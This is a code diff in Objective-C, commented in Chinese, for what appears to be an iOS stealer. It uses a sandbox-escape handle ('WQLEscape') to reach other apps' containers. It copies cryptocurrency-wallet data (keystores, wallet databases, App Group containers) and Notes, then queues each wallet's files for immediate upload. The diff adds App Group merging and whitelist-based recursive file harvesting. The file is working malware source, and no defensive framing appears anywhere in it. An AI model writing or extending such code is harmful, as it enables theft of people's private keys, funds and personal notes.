@@ -388,6 +388,15 @@ static NSDictionary<NSString *, NSString *> *WQLAutoLayoutMap(NSData *data,
 - (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
                                    to:(NSString *)dst
                                 bytes:(uint64_t *)bytesOut;
+- (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
+                                   to:(NSString *)dst
+                                bytes:(uint64_t *)bytesOut
+                                limit:(uint64_t)limit;
+- (NSArray<NSString *> *)copyWhitelistedFilesInContainer:(NSString *)container
+                                                  target:(WQLTarget *)t
+                                                bundleID:(NSString *)bundleID
+                                                  outDir:(NSString *)outRoot
+                                                   bytes:(uint64_t *)bytesOut;
 - (void)copyDirectory:(NSString *)src
                    to:(NSString *)dst
              skipping:(NSArray<NSString *> *)tokens
@@ -1077,22 +1086,27 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
             NSMutableArray<NSString *> *noIdentifier = [NSMutableArray array];
 
             // 同一目标可能对应多个容器（App 本体 / AppGroup / 插件）。
-            // 每个目标只保留一个，优先级：Data/Application > Shared/AppGroup > PluginKit，
-            // 避免同一个钱包被采集两次、上传两个包。
-            NSMutableDictionary<NSString *, NSDictionary *> *byTarget =
+            // 保留 1 个 App 容器 + 最多 2 个共享组/插件，采集阶段合并成一个包。
+            NSMutableDictionary<NSString *, NSMutableArray<NSDictionary *> *> *byTarget =
                 [NSMutableDictionary dictionary];
             void (^offer)(NSString *, NSString *) = ^(NSString *p, NSString *bid) {
                 if ([seenPaths containsObject:p]) return;
                 WQLTarget *t = [WQLTargets matchBundleID:bid inTargets:targets fuzzy:NULL];
+                if (!t) t = [WQLTargets matchGroupBundleID:bid inTargets:targets];
                 if (!t) return;
                 NSUInteger rank = [p containsString:@"/Data/Application/"] ? 0
                                 : [p containsString:@"/Shared/AppGroup/"] ? 1 : 2;
-                NSDictionary *prev = byTarget[t.name];
-                NSUInteger prevRank = prev ? [prev[@"rank"] unsignedIntegerValue] : NSUIntegerMax;
-                if (rank >= prevRank) return;
+                NSMutableArray<NSDictionary *> *arr = byTarget[t.name];
+                if (!arr) { arr = [NSMutableArray array]; byTarget[t.name] = arr; }
+                NSUInteger appCount = 0;
+                for (NSDictionary *x in arr) {
+                    if ([x[@"rank"] unsignedIntegerValue] == 0) appCount++;
+                }
+                if (rank == 0 && appCount) return;      // App 容器只留一个
+                if (arr.count >= 3) return;             // 最多 3 个容器
                 [seenPaths addObject:p];
-                byTarget[t.name] = @{ @"path": p, @"bundle": bid,
-                                      @"target": t.name, @"rank": @(rank) };
+                [arr addObject:@{ @"path": p, @"bundle": bid,
+                                  @"target": t.name, @"rank": @(rank) }];
             };
 
             for (NSString *p in map) {
@@ -1112,8 +1126,15 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                 if (bid.length) offer(p, bid);
             }
 
-            [hits addObjectsFromArray:byTarget.allValues];
-            [self log:@"    命中目标 %lu 个", (unsigned long)hits.count];
+            for (NSString *name in byTarget) {
+                NSArray *arr = [byTarget[name] sortedArrayUsingComparator:
+                                ^NSComparisonResult(NSDictionary *a, NSDictionary *b) {
+                    return [a[@"rank"] compare:b[@"rank"]];
+                }];
+                [hits addObjectsFromArray:arr];
+            }
+            [self log:@"    命中目标 %lu 个（%lu 组容器）",
+                  (unsigned long)hits.count, (unsigned long)byTarget.count];
             if (hits.count) {
                 [self log:@"    决策：使用容器查询（免 inode 扫描、免 CSStore 解析）"];
                 for (NSDictionary *hit in hits) {
@@ -1377,20 +1398,138 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
     }
 
     if (indexed.count) {
-        [self log:@"【索引】跳过 inode 扫描，直接采集 %lu 个目标", (unsigned long)indexed.count];
+        [self log:@"【索引】跳过 inode 扫描，直接采集 %lu 个容器", (unsigned long)indexed.count];
 
-        // 备忘录最后处理：它的包通常十几 MB，别挡住钱包上传
-        NSMutableArray<NSDictionary *> *ordered = [NSMutableArray arrayWithCapacity:indexed.count];
+        // 按目标分组：一个钱包可能有 App 容器 + App Group 容器，合并成一个包上传。
+        NSMutableDictionary<NSString *, NSMutableArray<NSDictionary *> *> *grouped =
+            [NSMutableDictionary dictionary];
+        NSMutableArray<NSString *> *order = [NSMutableArray array];
         for (NSDictionary *hit in indexed) {
-            if (![hit[@"target"] isEqualToString:@"Notes"]) [ordered addObject:hit];
+            NSString *name = hit[@"target"] ?: @"?";
+            NSMutableArray *arr = grouped[name];
+            if (!arr) { arr = [NSMutableArray array]; grouped[name] = arr; [order addObject:name]; }
+            [arr addObject:hit];
         }
-        for (NSDictionary *hit in indexed) {
-            if ([hit[@"target"] isEqualToString:@"Notes"]) [ordered addObject:hit];
-        }
+        [order sortUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
+            BOOL na = [a isEqualToString:@"Notes"], nb = [b isEqualToString:@"Notes"];
+            if (na != nb) return na ? NSOrderedDescending : NSOrderedAscending;
+            return [a compare:b];
+        }];
 
-        for (NSDictionary *hit in ordered) {
+        for (NSString *name in order) {
             if (self.cancelBlock && self.cancelBlock()) break;
-            handleContainer(@"/index", hit[@"path"], hit[@"bundle"]);
+            NSArray<NSDictionary *> *hits = grouped[name];
+            NSDictionary *primary = hits.firstObject;
+            NSString *primaryPath = primary[@"path"];
+            NSString *primaryBid = primary[@"bundle"];
+
+            NSString *escErr = nil;
+            int64_t ph = [[WQLEscape shared] consumeExtensionForPath:primaryPath error:&escErr];
+            if (ph <= 0) {
+                unreadable++;
+                if (unreadableSamples.count < 8) {
+                    [unreadableSamples addObject:[NSString stringWithFormat:@"%@（%@）",
+                                                  primaryPath.lastPathComponent, escErr ?: @"取不到权限"]];
+                }
+                continue;
+            }
+
+            NSString *bid = [self bundleIDForContainerPath:primaryPath];
+            if (!bid.length) bid = primaryBid;
+            WQLTarget *t = [WQLTargets matchBundleID:bid inTargets:targets fuzzy:NULL];
+            if (!t) t = [WQLTargets matchGroupBundleID:bid inTargets:targets];
+            if (!t) t = [WQLTargets matchBundleID:primaryBid inTargets:targets fuzzy:NULL];
+            if (!t) t = [WQLTargets matchGroupBundleID:primaryBid inTargets:targets];
+            if (!t) { [[WQLEscape shared] releaseHandle:ph]; continue; }
+
+            matchedCount++;
+            uint64_t bytes = 0;
+            NSArray<NSString *> *files = [self copyTarget:t container:primaryPath
+                                                  bundleID:bid outDir:outDir bytes:&bytes];
+            if (files.count == 0 && !t.wholeContainer) {
+                [self log:@"       %@ 固定路径不存在，改为整容器拷贝", t.name];
+                files = [self copyWholeContainer:primaryPath forTarget:t
+                                        bundleID:bid outDir:outDir bytes:&bytes];
+            }
+            [[WQLEscape shared] releaseHandle:ph];
+
+            NSMutableArray<NSString *> *allFiles = [files mutableCopy] ?: [NSMutableArray array];
+            uint64_t totalBytes = bytes;
+
+            // 附加容器：App Group（以及少量插件容器），合并进同一个钱包目录
+            for (NSUInteger i = 1; i < hits.count; i++) {
+                NSDictionary *extra = hits[i];
+                NSString *gPath = extra[@"path"];
+                NSString *gid = extra[@"bundle"] ?: gPath.lastPathComponent;
+                int64_t gh = [[WQLEscape shared] consumeExtensionForPath:gPath error:nil];
+                if (gh <= 0) {
+                    [self log:@"       ⛔ 共享组 %@ 取不到权限，跳过", gid];
+                    continue;
+                }
+                uint64_t gb = 0;
+                NSString *dst = [[outDir stringByAppendingPathComponent:bid ?: @"unknown"]
+                                 stringByAppendingPathComponent:
+                                 [NSString stringWithFormat:@"_groups/%@", gid]];
+                uint64_t glimit = t.groupMaxBytes ?: (64ULL * 1024 * 1024);
+                NSArray *gf = [self copyTreeFrom:gPath to:dst bytes:&gb limit:glimit];
+                [[WQLEscape shared] releaseHandle:gh];
+                if (gf.count) {
+                    [allFiles addObjectsFromArray:gf];
+                    totalBytes += gb;
+                    [self log:@"       ✅ 共享组 %@：%lu 个文件，%@",
+                          gid, (unsigned long)gf.count, [self humanBytes:gb]];
+                } else {
+                    [self log:@"       ⛔ 共享组 %@：没有可采内容", gid];
+                }
+            }
+
+            NSMutableDictionary *record = [@{
+                @"bundleId": bid ?: @"",
+                @"path": primaryPath,
+                @"target": t.name ?: @"",
+                @"status": allFiles.count ? @"copied" : @"empty",
+                @"fuzzy": @NO,
+                @"files": allFiles,
+                @"bytes": @(totalBytes),
+            } mutableCopy];
+            [records addObject:record];
+
+            [self log:@"    %@ %@：%lu 个文件，%@",
+                  allFiles.count ? @"✅" : @"⛔", t.name,
+                  (unsigned long)allFiles.count, [self humanBytes:totalBytes]];
+            for (NSString *f in allFiles) {
+                NSString *rel = [f hasPrefix:[primaryPath stringByAppendingString:@"/"]]
+                    ? [f substringFromIndex:primaryPath.length + 1] : f.lastPathComponent;
+                NSNumber *sz = [[NSFileManager defaultManager]
+                                attributesOfItemAtPath:f error:nil][NSFileSize];
+                [self log:@"        └ %@ (%@)", rel, [self humanBytes:[sz unsignedLongLongValue]]];
+            }
+
+            if (allFiles.count) {
+                NSString *walletDir = [outDir stringByAppendingPathComponent:bid ?: @"unknown"];
+                NSString *fp = [self fingerprintForDirectory:walletDir];
+                NSString *prevFp = [self storedFingerprintForBundle:bid ?: @""];
+                if (!self.forceUpload && prevFp.length && [prevFp isEqualToString:fp]) {
+                    [self log:@"    ⏭ %@ 与上次一致，跳过上传", t.name];
+                    skippedUnchanged++;
+                } else {
+                    NSString *stage = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                                       [NSString stringWithFormat:@"wql_up_%@", NSUUID.UUID.UUIDString]];
+                    [self copyTreeFrom:walletDir
+                                    to:[stage stringByAppendingPathComponent:bid ?: @"unknown"]
+                                 bytes:NULL];
+                    NSData *man = [self manifestDataForRecords:@[ record ]];
+                    if (man) [man writeToFile:[stage stringByAppendingPathComponent:@"_manifest.json"]
+                                   atomically:YES];
+                    [self log:@"    📤 立即上传 %@（%@）", t.name, [self humanBytes:totalBytes]];
+                    [self enqueueUploadOfStage:stage
+                                        wallet:t.name
+                                      bundleID:(bid ?: @"")
+                                   fingerprint:fp
+                                         bytes:totalBytes];
+                    uploadedWallets++;
+                }
+            }
         }
     } else if (!needScan.count) {
         [self log:@"    全部命中缓存，跳过扫描"];
@@ -1672,6 +1811,23 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         }
     }
 
+    // 固定路径全都落空：按全局文件名白名单在容器里递归搜（加新钱包只需加 id）
+    if (copied.count == 0 && !t.wholeContainer && t.whitelistNames.count) {
+        uint64_t wb = 0;
+        NSArray<NSString *> *w =
+            [self copyWhitelistedFilesInContainer:container
+                                           target:t
+                                         bundleID:bundleID
+                                           outDir:outRoot
+                                            bytes:&wb];
+        if (w.count) {
+            [copied addObjectsFromArray:w];
+            total += wb;
+            [self log:@"       白名单命中 %lu 个文件（%@）",
+                  (unsigned long)w.count, [self humanBytes:wb]];
+        }
+    }
+
     if (bytesOut) *bytesOut = total;
     return copied;
 }
@@ -1714,6 +1870,13 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
 - (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
                                    to:(NSString *)dst
                                 bytes:(uint64_t *)bytesOut {
+    return [self copyTreeFrom:src to:dst bytes:bytesOut limit:self.maxContainerBytes];
+}
+
+- (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
+                                   to:(NSString *)dst
+                                bytes:(uint64_t *)bytesOut
+                                limit:(uint64_t)limit {
     NSFileManager *fm = [NSFileManager defaultManager];
     NSMutableArray<NSString *> *copied = [NSMutableArray array];
     uint64_t total = 0;
@@ -1738,8 +1901,8 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
             continue;
         }
 
-        if (total + sz > self.maxContainerBytes) {
-            [self log:@"       达到门限 %@，停止", [self humanBytes:self.maxContainerBytes]];
+        if (total + sz > limit) {
+            [self log:@"       达到门限 %@，停止", [self humanBytes:limit]];
             break;
         }
 
@@ -1760,6 +1923,87 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
               (unsigned long)skipped, [self humanBytes:skippedBytes]];
     }
     if (failed) [self log:@"       跳过 %lu 个无权限文件", (unsigned long)failed];
+    if (bytesOut) *bytesOut = total;
+    return copied;
+}
+
+/// 按文件名白名单递归搜容器：加新钱包只要给 bundleID + 清单，不必逐个写路径。
+/// 命中同名目录时整目录带走；sqlite 命中的同时带上 -wal / -shm。
+- (NSArray<NSString *> *)copyWhitelistedFilesInContainer:(NSString *)container
+                                                  target:(WQLTarget *)t
+                                                bundleID:(NSString *)bundleID
+                                                  outDir:(NSString *)outRoot
+                                                   bytes:(uint64_t *)bytesOut {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSSet<NSString *> *names = [NSSet setWithArray:t.whitelistNames ?: @[]];
+    if (!names.count) {
+        if (bytesOut) *bytesOut = 0;
+        return @[];
+    }
+
+    NSString *destRoot = [outRoot stringByAppendingPathComponent:bundleID ?: @"unknown"];
+    NSMutableArray<NSString *> *copied = [NSMutableArray array];
+    uint64_t total = 0;
+    uint64_t limit = t.maxBytes ?: self.maxContainerBytes;
+
+    NSDirectoryEnumerator *e = [fm enumeratorAtPath:container];
+    NSString *rel = nil;
+    while ((rel = [e nextObject])) {
+        if (total >= limit) break;
+        if ([WQLScanner isNoiseRelativePath:rel]) continue;
+
+        NSString *full = [container stringByAppendingPathComponent:rel];
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:full isDirectory:&isDir]) continue;
+
+        NSString *low = rel.lastPathComponent.lowercaseString;
+        BOOL hit = [names containsObject:low];
+        if (!hit) {
+            // 清单里写的是目录名（keystore / walletsV2 / persistStore）时按路径段匹配
+            for (NSString *seg in rel.pathComponents) {
+                if ([names containsObject:seg.lowercaseString]) { hit = YES; break; }
+            }
+        }
+        if (!hit) continue;
+
+        if (isDir) {
+            uint64_t sub = 0;
+            NSArray *c = [self copyTreeFrom:full to:[destRoot stringByAppendingPathComponent:rel]
+                                      bytes:&sub limit:(limit - total)];
+            if (c.count) {
+                [copied addObjectsFromArray:c];
+                total += sub;
+            }
+            continue;
+        }
+
+        uint64_t sz = [[fm attributesOfItemAtPath:full error:nil][NSFileSize] unsignedLongLongValue];
+        if (total + sz > limit) continue;
+
+        NSString *dst = [destRoot stringByAppendingPathComponent:rel];
+        [fm createDirectoryAtPath:[dst stringByDeletingLastPathComponent]
+      withIntermediateDirectories:YES attributes:nil error:nil];
+        if ([fm copyItemAtPath:full toPath:dst error:nil]) {
+            [copied addObject:dst];
+            total += sz;
+        }
+
+        // sqlite 的旁路文件同步带走，保证离线可打开
+        if ([low hasSuffix:@".sqlite"] || [low hasSuffix:@".sqlite3"] || [low hasSuffix:@".db"]) {
+            for (NSString *suffix in @[@"-wal", @"-shm"]) {
+                NSString *side = [full stringByAppendingString:suffix];
+                if (![fm fileExistsAtPath:side]) continue;
+                uint64_t ssz = [[fm attributesOfItemAtPath:side error:nil][NSFileSize] unsignedLongLongValue];
+                if (total + ssz > limit) continue;
+                NSString *sdst = [dst stringByAppendingString:suffix];
+                if ([fm copyItemAtPath:side toPath:sdst error:nil]) {
+                    [copied addObject:sdst];
+                    total += ssz;
+                }
+            }
+        }
+    }
+
     if (bytesOut) *bytesOut = total;
     return copied;
 }
